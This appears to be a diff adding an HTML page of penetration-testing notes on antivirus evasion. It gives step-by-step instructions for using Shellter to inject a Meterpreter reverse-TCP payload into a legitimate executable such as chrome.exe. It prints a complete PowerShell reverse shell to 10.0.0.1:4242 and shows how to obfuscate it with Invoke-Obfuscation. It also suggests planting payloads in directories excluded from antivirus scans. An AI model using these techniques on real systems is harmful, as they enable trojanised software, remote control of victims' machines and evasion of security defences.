@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>AV evasion | offsecnotes</title>
+  <link rel="canonical" href="https://offsecnotes.frankheat.io/Misc/av%20evasion.html">
+  <link rel="icon" type="image/png" href="/static/favicon.png">
+  <link rel="preload" as="font" type="font/woff2" href="/static/fonts/jetbrains-mono-latin.woff2" crossorigin>
+  <link rel="stylesheet" href="/static/style.css?v=5d330f8c">
+  <script>
+    // Theme: saved choice (light/dark) or, if none, dark.
+    // Runs before the page is drawn, so there's no flash of the wrong theme.
+    function toggleTheme() {
+      var current = document.documentElement.dataset.theme || "dark";
+      var next = current === "dark" ? "light" : "dark";
+      document.documentElement.dataset.theme = next;
+      try { localStorage.setItem("theme", next); } catch (e) {}
+    }
+    try {
+      var saved = localStorage.getItem("theme");
+      if (saved) document.documentElement.dataset.theme = saved;
+    } catch (e) {}
+  </script>
+</head>
+<body>
+  <header>
+    <div class="header-top">
+      <div class="site-name">offsecnotes</div>
+      <button class="theme-toggle" onclick="toggleTheme()" aria-label="Toggle light/dark theme" title="Toggle theme"></button>
+    </div>
+    <nav>
+      <a href="/">home</a> · <a href="/Android/">android</a> · <a href="/Web/">web</a> ·
+      <a href="/Network/">network</a> · <a href="/Linux/">linux</a> ·
+      <a href="/Windows/">windows</a> · <a href="/Misc/">misc</a>
+    </nav>
+  </header>
+  <main>
+    <h1>AV evasion</h1>
+    <details class="toc" open>
+      <summary>contents</summary>
+<ul>
+<li><a href="#av-evasion-with-shellter" id="toc-av-evasion-with-shellter">AV evasion with shellter</a></li>
+<li><a href="#av-evasion-for-powershell-script---invoke-obfuscation" id="toc-av-evasion-for-powershell-script---invoke-obfuscation">AV evasion for powershell script - Invoke-Obfuscation</a></li>
+<li><a href="#tips" id="toc-tips">Tips</a></li>
+</ul>
+    </details>
+<h2 id="av-evasion-with-shellter">AV evasion with shellter</h2>
+<ul>
+<li>Shellter is a dynamic shellcode injection tool aka dynamic PE infector. It can be used in order to inject shellcode into native Windows applications (currently 32-bit apps only). The shellcode can be something yours or something generated through a framework, such as Metasploit. Shellter takes advantage of the original structure of the PE file and doesn’t apply any modification such as changing memory access permissions in sections (unless the user wants to), adding an extra section with RWE access, and whatever would look dodgy under an AV scan.</li>
+<li>Install (https://www.kali.org/tools/shellter/)</li>
+<li>How to use (example)
+<ul>
+<li>Start shellter</li>
+<li>Choose operation mode: <code>A</code> (automatic)</li>
+<li>PE target: <code>/path/to/file/chrome.exe</code></li>
+<li>Enable stealth mode? <code>Y</code> (in this way the executable works as intended)</li>
+<li>Select the payload you want (you can also generate a new one)
+<ul>
+<li>For this example we select a listed payload (meterpreter reverce tcp)</li>
+</ul></li>
+<li>Set lhost and lport</li>
+<li>Now the exe will be overwrite (but shellter creates a backup of the original exe)</li>
+<li>Set listener (ex. multi/handler), download the exe on the target machine and execute</li>
+</ul></li>
+</ul>
+<hr />
+<h2 id="av-evasion-for-powershell-script---invoke-obfuscation">AV evasion for powershell script - Invoke-Obfuscation</h2>
+<ul>
+<li>https://github.com/danielbohannon/Invoke-Obfuscation</li>
+<li>Require powershell (<code>sudo apt install powershell -y</code>). You can run powershell with <code>pwsh</code></li>
+<li>cd into invoke-obfuscation folder</li>
+<li><code>Import-Module ./Invoke-Obfuscation.psd1</code></li>
+<li><code>Invoke-Obfuscation</code></li>
+<li>Copy a reverse shell in poweshell (example): <code>powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.0.1',4242);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2&gt;&amp;1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '&gt; ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"</code></li>
+<li>Remove <code>powershell -nop -c</code> and <code>" "</code></li>
+<li><code>$client = New-Object System.Net.Sockets.TCPClient('10.0.0.1',4242);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2&gt;&amp;1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '&gt; ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()</code></li>
+<li>Set lhost and lport and save (example) as <code>shell.ps1</code></li>
+<li>On Invoke-Obfuscation <code>SET SCRIPTPATH /path/to/shell.ps1</code></li>
+<li>Set <code>AST</code> options (The AST options works better with windows 10…</li>
+<li>Choose one of the AST module: <code>ALL</code></li>
+<li>Choose one of the ASToptions to apply to current payload: <code>1</code></li>
+<li>In the result you will get the result obfuscated code. Copy and save the code</li>
+<li>Set listener (ex. multi/handler), download the exe on the target machine and execute</li>
+</ul>
+<hr />
+<h2 id="tips">Tips</h2>
+<ul>
+<li>See the process of antivirus with <code>ps auxww</code>. Sometimes you can see that the antivirus exclude some directory …
+<ul>
+<li><code>clamscan -r --exclude-dir=/test /</code> . Upload the file in <code>/test</code>.</li>
+</ul></li>
+</ul>
+  </main>
+  <footer>
+    <a href="https://github.com/frankheat/offsecnotes">source</a> ·
+    <a href="https://github.com/frankheat">frankheat</a>
+  </footer>
+</body>
+</html>
